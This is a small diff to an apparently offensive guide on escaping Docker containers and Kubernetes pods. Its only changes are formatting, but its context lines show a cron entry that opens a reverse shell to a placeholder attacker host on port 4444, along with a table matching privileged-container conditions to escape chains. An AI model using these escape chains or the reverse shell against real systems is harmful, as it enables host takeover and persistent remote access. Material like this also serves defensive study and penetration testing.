@@ -1,6 +1,5 @@
 # Docker Escape Chains & Kubernetes Escape Paths
 
-
 ---
 
 ## 1. ESCAPE CHAIN: PRIVILEGED CONTAINER → HOST ROOT
@@ -281,7 +280,7 @@ echo '* * * * * root bash -i >& /dev/tcp/ATTACKER/4444 0>&1' >> /host/etc/cronta
 ## 6. ESCAPE CHAIN SELECTION MATRIX
 
 | Available Condition | Best Escape Chain | Section |
-|---|---|---|
+| --- | --- | --- |
 | `--privileged` flag | Mount host disk + chroot | §1.1 |
 | `--privileged` + hostPID | nsenter -t 1 | §1.2 |
 | Docker socket mounted | Create privileged container | §2 |
